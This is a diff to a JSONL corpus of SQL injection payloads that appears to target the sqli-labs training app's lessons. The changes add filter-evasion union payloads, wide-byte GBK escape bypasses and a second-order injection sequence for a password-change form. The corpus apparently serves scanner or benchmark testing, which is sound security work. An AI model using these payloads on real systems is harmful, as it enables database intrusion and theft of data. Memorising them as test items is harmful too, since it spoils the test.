@@ -95,15 +95,15 @@
 {"path": "/Less-26/", "method": "GET", "location": "query", "param": "id", "raw": "1'||'1'='1", "decoded": "1'||'1'='1", "family": "boolean"}
 {"path": "/Less-26/", "method": "GET", "location": "query", "param": "id", "raw": "1'||extractvalue(1,concat(0x7e,database()))||'1'='1", "decoded": "1'||extractvalue(1,concat(0x7e,database()))||'1'='1", "family": "error"}
 {"path": "/Less-26/", "method": "GET", "location": "query", "param": "id", "raw": "1'||SLEEP(1)||'1'='2", "decoded": "1'||SLEEP(1)||'1'='2", "family": "time"}
-{"path": "/Less-26/", "method": "GET", "location": "query", "param": "id", "raw": "0'union(select 1,2,3)||'1'='1", "decoded": "0'union(select 1,2,3)||'1'='1", "family": "union"}
+{"path": "/Less-26/", "method": "GET", "location": "query", "param": "id", "raw": "0'||EXISTS(SELECT(1)UNION(SELECT(2)))||'1'='2", "decoded": "0'||EXISTS(SELECT(1)UNION(SELECT(2)))||'1'='2", "family": "union"}
 {"path": "/Less-27/", "method": "GET", "location": "query", "param": "id", "raw": "1'||'1'='1", "decoded": "1'||'1'='1", "family": "boolean"}
 {"path": "/Less-27/", "method": "GET", "location": "query", "param": "id", "raw": "1'||extractvalue(1,concat(0x7e,database()))||'1'='1", "decoded": "1'||extractvalue(1,concat(0x7e,database()))||'1'='1", "family": "error"}
 {"path": "/Less-27/", "method": "GET", "location": "query", "param": "id", "raw": "1'||SLEEP(1)||'1'='2", "decoded": "1'||SLEEP(1)||'1'='2", "family": "time"}
-{"path": "/Less-27/", "method": "GET", "location": "query", "param": "id", "raw": "0'UNION(SELECT 1,2,3)||'1'='1", "decoded": "0'UNION(SELECT 1,2,3)||'1'='1", "family": "union"}
+{"path": "/Less-27/", "method": "GET", "location": "query", "param": "id", "raw": "0'UnIoN\tSeLeCt\t1,2,3||'1'='1", "decoded": "0'UnIoN\tSeLeCt\t1,2,3||'1'='1", "family": "union"}
 {"path": "/Less-28/", "method": "GET", "location": "query", "param": "id", "raw": "1'||'1'='1", "decoded": "1'||'1'='1", "family": "boolean"}
 {"path": "/Less-28/", "method": "GET", "location": "query", "param": "id", "raw": "1'||extractvalue(1,concat(0x7e,database()))||'1'='1", "decoded": "1'||extractvalue(1,concat(0x7e,database()))||'1'='1", "family": "error"}
 {"path": "/Less-28/", "method": "GET", "location": "query", "param": "id", "raw": "1'||SLEEP(1)||'1'='2", "decoded": "1'||SLEEP(1)||'1'='2", "family": "time"}
-{"path": "/Less-28/", "method": "GET", "location": "query", "param": "id", "raw": "0'UNION(SELECT 1,2,3)||'1'='1", "decoded": "0'UNION(SELECT 1,2,3)||'1'='1", "family": "union"}
+{"path": "/Less-28/", "method": "GET", "location": "query", "param": "id", "raw": "0')UNION(SELECT(1),2,3)ORDER\tBY('1'='1", "decoded": "0')UNION(SELECT(1),2,3)ORDER\tBY('1'='1", "family": "union"}
 {"path": "/Less-29/", "method": "GET", "location": "query", "param": "id", "raw": "1' OR '1'='1", "decoded": "1' OR '1'='1", "family": "boolean"}
 {"path": "/Less-29/", "method": "GET", "location": "query", "param": "id", "raw": "0' UNION SELECT 1,2,3-- ", "decoded": "0' UNION SELECT 1,2,3-- ", "family": "union"}
 {"path": "/Less-29/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
@@ -116,30 +116,30 @@
 {"path": "/Less-31/", "method": "GET", "location": "query", "param": "id", "raw": "0\") UNION SELECT 1,2,3-- ", "decoded": "0\") UNION SELECT 1,2,3-- ", "family": "union"}
 {"path": "/Less-31/", "method": "GET", "location": "query", "param": "id", "raw": "1\") AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "1\") AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
 {"path": "/Less-31/", "method": "GET", "location": "query", "param": "id", "raw": "1\") AND SLEEP(1)-- ", "decoded": "1\") AND SLEEP(1)-- ", "family": "time"}
-{"path": "/Less-32/", "method": "GET", "location": "query", "param": "id", "raw": "1' OR '1'='1", "decoded": "1' OR '1'='1", "family": "boolean"}
-{"path": "/Less-32/", "method": "GET", "location": "query", "param": "id", "raw": "0' UNION SELECT 1,2,3-- ", "decoded": "0' UNION SELECT 1,2,3-- ", "family": "union"}
-{"path": "/Less-32/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
-{"path": "/Less-32/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND SLEEP(1)-- ", "decoded": "1' AND SLEEP(1)-- ", "family": "time"}
-{"path": "/Less-33/", "method": "GET", "location": "query", "param": "id", "raw": "1' OR '1'='1", "decoded": "1' OR '1'='1", "family": "boolean"}
-{"path": "/Less-33/", "method": "GET", "location": "query", "param": "id", "raw": "0' UNION SELECT 1,2,3-- ", "decoded": "0' UNION SELECT 1,2,3-- ", "family": "union"}
-{"path": "/Less-33/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
-{"path": "/Less-33/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND SLEEP(1)-- ", "decoded": "1' AND SLEEP(1)-- ", "family": "time"}
-{"path": "/Less-34/", "method": "POST", "location": "body-form", "param": "uname", "raw": "admin' OR '1'='1'-- ", "decoded": "admin' OR '1'='1'-- ", "family": "boolean", "extra": {"passwd": "x", "submit": "Submit"}}
-{"path": "/Less-34/", "method": "POST", "location": "body-form", "param": "uname", "raw": "0' UNION SELECT 1,2-- ", "decoded": "0' UNION SELECT 1,2-- ", "family": "union", "extra": {"passwd": "x", "submit": "Submit"}}
-{"path": "/Less-34/", "method": "POST", "location": "body-form", "param": "uname", "raw": "admin' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "admin' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error", "extra": {"passwd": "x", "submit": "Submit"}}
-{"path": "/Less-34/", "method": "POST", "location": "body-form", "param": "uname", "raw": "admin' AND SLEEP(1)-- ", "decoded": "admin' AND SLEEP(1)-- ", "family": "time", "extra": {"passwd": "x", "submit": "Submit"}}
+{"path": "/Less-32/", "method": "GET", "location": "query", "param": "id", "raw": "丁' OR 1=1-- ", "decoded": "丁\\' OR 1=1-- ", "family": "boolean"}
+{"path": "/Less-32/", "method": "GET", "location": "query", "param": "id", "raw": "丁' UNION SELECT 1,2,3-- ", "decoded": "丁\\' UNION SELECT 1,2,3-- ", "family": "union"}
+{"path": "/Less-32/", "method": "GET", "location": "query", "param": "id", "raw": "丁' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "丁\\' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
+{"path": "/Less-32/", "method": "GET", "location": "query", "param": "id", "raw": "丁' AND SLEEP(1)-- ", "decoded": "丁\\' AND SLEEP(1)-- ", "family": "time"}
+{"path": "/Less-33/", "method": "GET", "location": "query", "param": "id", "raw": "丁' OR 1=1-- ", "decoded": "丁\\' OR 1=1-- ", "family": "boolean"}
+{"path": "/Less-33/", "method": "GET", "location": "query", "param": "id", "raw": "丁' UNION SELECT 1,2,3-- ", "decoded": "丁\\' UNION SELECT 1,2,3-- ", "family": "union"}
+{"path": "/Less-33/", "method": "GET", "location": "query", "param": "id", "raw": "丁' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "丁\\' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
+{"path": "/Less-33/", "method": "GET", "location": "query", "param": "id", "raw": "丁' AND SLEEP(1)-- ", "decoded": "丁\\' AND SLEEP(1)-- ", "family": "time"}
+{"path": "/Less-34/", "method": "POST", "location": "body-form", "param": "uname", "raw": "丁' OR 1=1-- ", "decoded": "丁\\' OR 1=1-- ", "family": "boolean", "extra": {"passwd": "x", "submit": "Submit"}}
+{"path": "/Less-34/", "method": "POST", "location": "body-form", "param": "uname", "raw": "丁' UNION SELECT 1,2-- ", "decoded": "丁\\' UNION SELECT 1,2-- ", "family": "union", "extra": {"passwd": "x", "submit": "Submit"}}
+{"path": "/Less-34/", "method": "POST", "location": "body-form", "param": "uname", "raw": "丁' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "丁\\' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error", "extra": {"passwd": "x", "submit": "Submit"}}
+{"path": "/Less-34/", "method": "POST", "location": "body-form", "param": "uname", "raw": "丁' AND SLEEP(1)-- ", "decoded": "丁\\' AND SLEEP(1)-- ", "family": "time", "extra": {"passwd": "x", "submit": "Submit"}}
 {"path": "/Less-35/", "method": "GET", "location": "query", "param": "id", "raw": "1 OR 1=1", "decoded": "1 OR 1=1", "family": "boolean"}
 {"path": "/Less-35/", "method": "GET", "location": "query", "param": "id", "raw": "0 UNION SELECT 1,2,3", "decoded": "0 UNION SELECT 1,2,3", "family": "union"}
 {"path": "/Less-35/", "method": "GET", "location": "query", "param": "id", "raw": "1 AND extractvalue(1,concat(0x7e,database()))", "decoded": "1 AND extractvalue(1,concat(0x7e,database()))", "family": "error"}
 {"path": "/Less-35/", "method": "GET", "location": "query", "param": "id", "raw": "1 AND SLEEP(1)", "decoded": "1 AND SLEEP(1)", "family": "time"}
-{"path": "/Less-36/", "method": "GET", "location": "query", "param": "id", "raw": "1' OR '1'='1", "decoded": "1' OR '1'='1", "family": "boolean"}
-{"path": "/Less-36/", "method": "GET", "location": "query", "param": "id", "raw": "0' UNION SELECT 1,2,3-- ", "decoded": "0' UNION SELECT 1,2,3-- ", "family": "union"}
-{"path": "/Less-36/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
-{"path": "/Less-36/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND SLEEP(1)-- ", "decoded": "1' AND SLEEP(1)-- ", "family": "time"}
-{"path": "/Less-37/", "method": "POST", "location": "body-form", "param": "uname", "raw": "admin' OR '1'='1'-- ", "decoded": "admin' OR '1'='1'-- ", "family": "boolean", "extra": {"passwd": "x", "submit": "Submit"}}
-{"path": "/Less-37/", "method": "POST", "location": "body-form", "param": "uname", "raw": "0' UNION SELECT 1,2-- ", "decoded": "0' UNION SELECT 1,2-- ", "family": "union", "extra": {"passwd": "x", "submit": "Submit"}}
-{"path": "/Less-37/", "method": "POST", "location": "body-form", "param": "uname", "raw": "admin' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "admin' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error", "extra": {"passwd": "x", "submit": "Submit"}}
-{"path": "/Less-37/", "method": "POST", "location": "body-form", "param": "uname", "raw": "admin' AND SLEEP(1)-- ", "decoded": "admin' AND SLEEP(1)-- ", "family": "time", "extra": {"passwd": "x", "submit": "Submit"}}
+{"path": "/Less-36/", "method": "GET", "location": "query", "param": "id", "raw": "丁' OR 1=1-- ", "decoded": "丁\\' OR 1=1-- ", "family": "boolean"}
+{"path": "/Less-36/", "method": "GET", "location": "query", "param": "id", "raw": "丁' UNION SELECT 1,2,3-- ", "decoded": "丁\\' UNION SELECT 1,2,3-- ", "family": "union"}
+{"path": "/Less-36/", "method": "GET", "location": "query", "param": "id", "raw": "丁' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "丁\\' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
+{"path": "/Less-36/", "method": "GET", "location": "query", "param": "id", "raw": "丁' AND SLEEP(1)-- ", "decoded": "丁\\' AND SLEEP(1)-- ", "family": "time"}
+{"path": "/Less-37/", "method": "POST", "location": "body-form", "param": "uname", "raw": "丁' OR 1=1-- ", "decoded": "丁\\' OR 1=1-- ", "family": "boolean", "extra": {"passwd": "x", "submit": "Submit"}}
+{"path": "/Less-37/", "method": "POST", "location": "body-form", "param": "uname", "raw": "丁' UNION SELECT 1,2-- ", "decoded": "丁\\' UNION SELECT 1,2-- ", "family": "union", "extra": {"passwd": "x", "submit": "Submit"}}
+{"path": "/Less-37/", "method": "POST", "location": "body-form", "param": "uname", "raw": "丁' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "丁\\' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error", "extra": {"passwd": "x", "submit": "Submit"}}
+{"path": "/Less-37/", "method": "POST", "location": "body-form", "param": "uname", "raw": "丁' AND SLEEP(1)-- ", "decoded": "丁\\' AND SLEEP(1)-- ", "family": "time", "extra": {"passwd": "x", "submit": "Submit"}}
 {"path": "/Less-38/", "method": "GET", "location": "query", "param": "id", "raw": "1' OR '1'='1", "decoded": "1' OR '1'='1", "family": "boolean"}
 {"path": "/Less-38/", "method": "GET", "location": "query", "param": "id", "raw": "0' UNION SELECT 1,2,3-- ", "decoded": "0' UNION SELECT 1,2,3-- ", "family": "union"}
 {"path": "/Less-38/", "method": "GET", "location": "query", "param": "id", "raw": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "decoded": "1' AND extractvalue(1,concat(0x7e,database()))-- ", "family": "error"}
@@ -256,15 +256,16 @@
 {"path": "/Less-26a/", "method": "GET", "location": "query", "param": "id", "raw": "1'||'1'='1", "decoded": "1'||'1'='1", "family": "boolean"}
 {"path": "/Less-26a/", "method": "GET", "location": "query", "param": "id", "raw": "1'||extractvalue(1,concat(0x7e,database()))||'1'='1", "decoded": "1'||extractvalue(1,concat(0x7e,database()))||'1'='1", "family": "error"}
 {"path": "/Less-26a/", "method": "GET", "location": "query", "param": "id", "raw": "1'||SLEEP(1)||'1'='2", "decoded": "1'||SLEEP(1)||'1'='2", "family": "time"}
-{"path": "/Less-26a/", "method": "GET", "location": "query", "param": "id", "raw": "0'union(select 1,2,3)||'1'='1", "decoded": "0'union(select 1,2,3)||'1'='1", "family": "union"}
+{"path": "/Less-26a/", "method": "GET", "location": "query", "param": "id", "raw": "0')||EXISTS(SELECT(1)UNION(SELECT(2)))||('1'='2", "decoded": "0')||EXISTS(SELECT(1)UNION(SELECT(2)))||('1'='2", "family": "union"}
 {"path": "/Less-27a/", "method": "GET", "location": "query", "param": "id", "raw": "1\"||\"1\"=\"1", "decoded": "1\"||\"1\"=\"1", "family": "boolean"}
 {"path": "/Less-27a/", "method": "GET", "location": "query", "param": "id", "raw": "1\"||extractvalue(1,concat(0x7e,database()))||\"1\"=\"1", "decoded": "1\"||extractvalue(1,concat(0x7e,database()))||\"1\"=\"1", "family": "error"}
 {"path": "/Less-27a/", "method": "GET", "location": "query", "param": "id", "raw": "1\"||SLEEP(1)||\"1\"=\"2", "decoded": "1\"||SLEEP(1)||\"1\"=\"2", "family": "time"}
-{"path": "/Less-27a/", "method": "GET", "location": "query", "param": "id", "raw": "0'UNION(SELECT 1,2,3)||'1'='1", "decoded": "0'UNION(SELECT 1,2,3)||'1'='1", "family": "union"}
+{"path": "/Less-27a/", "method": "GET", "location": "query", "param": "id", "raw": "0\"UnIoN\tSeLeCt\t1,2,3||\"1\"=\"1", "decoded": "0\"UnIoN\tSeLeCt\t1,2,3||\"1\"=\"1", "family": "union"}
 {"path": "/Less-28a/", "method": "GET", "location": "query", "param": "id", "raw": "1'||'1'='1", "decoded": "1'||'1'='1", "family": "boolean"}
 {"path": "/Less-28a/", "method": "GET", "location": "query", "param": "id", "raw": "1'||extractvalue(1,concat(0x7e,database()))||'1'='1", "decoded": "1'||extractvalue(1,concat(0x7e,database()))||'1'='1", "family": "error"}
 {"path": "/Less-28a/", "method": "GET", "location": "query", "param": "id", "raw": "1'||SLEEP(1)||'1'='2", "decoded": "1'||SLEEP(1)||'1'='2", "family": "time"}
 {"path": "/Less-28a/", "method": "GET", "location": "query", "param": "id", "raw": "0'UNION(SELECT 1,2,3)||'1'='1", "decoded": "0'UNION(SELECT 1,2,3)||'1'='1", "family": "union"}
+{"path": "/Less-24/pass_change.php", "method": "POST", "location": "body-form", "param": "password", "raw": "\\", "decoded": "\\", "value": "NewPass1", "family": "quote_break", "extra": {"current_password": "x", "re_password": "NewPass1", "submit": "Reset"}, "pre": [{"method": "POST", "path": "/Less-24/login_create.php", "data": {"username": "{nonce}{payload}", "password": "x", "re_password": "x", "submit": "Register"}}, {"method": "POST", "path": "/Less-24/login.php", "data": {"login_user": "{nonce}{payload}", "login_password": "x", "mysubmit": "Login"}}]}
 {"path": "/Less-24/pass_change.php", "method": "POST", "location": "body-form", "param": "password", "raw": "' AND '1'='1'#", "decoded": "' AND '1'='1'#", "value": "NewPass1", "family": "boolean", "extra": {"current_password": "x", "re_password": "NewPass1", "submit": "Reset"}, "pre": [{"method": "POST", "path": "/Less-24/login_create.php", "data": {"username": "{nonce}{payload}", "password": "x", "re_password": "x", "submit": "Register"}}, {"method": "POST", "path": "/Less-24/login.php", "data": {"login_user": "{nonce}{payload}", "login_password": "x", "mysubmit": "Login"}}]}
 {"path": "/Less-24/pass_change.php", "method": "POST", "location": "body-form", "param": "password", "raw": "' AND '1'='2'#", "decoded": "' AND '1'='2'#", "value": "NewPass1", "family": "boolean", "extra": {"current_password": "x", "re_password": "NewPass1", "submit": "Reset"}, "pre": [{"method": "POST", "path": "/Less-24/login_create.php", "data": {"username": "{nonce}{payload}", "password": "x", "re_password": "x", "submit": "Register"}}, {"method": "POST", "path": "/Less-24/login.php", "data": {"login_user": "{nonce}{payload}", "login_password": "x", "mysubmit": "Login"}}]}
 {"path": "/Less-24/pass_change.php", "method": "POST", "location": "body-form", "param": "password", "raw": "' AND count(*)#", "decoded": "' AND count(*)#", "value": "NewPass1", "family": "error", "extra": {"current_password": "x", "re_password": "NewPass1", "submit": "Reset"}, "pre": [{"method": "POST", "path": "/Less-24/login_create.php", "data": {"username": "{nonce}{payload}", "password": "x", "re_password": "x", "submit": "Register"}}, {"method": "POST", "path": "/Less-24/login.php", "data": {"login_user": "{nonce}{payload}", "login_password": "x", "mysubmit": "Login"}}]}
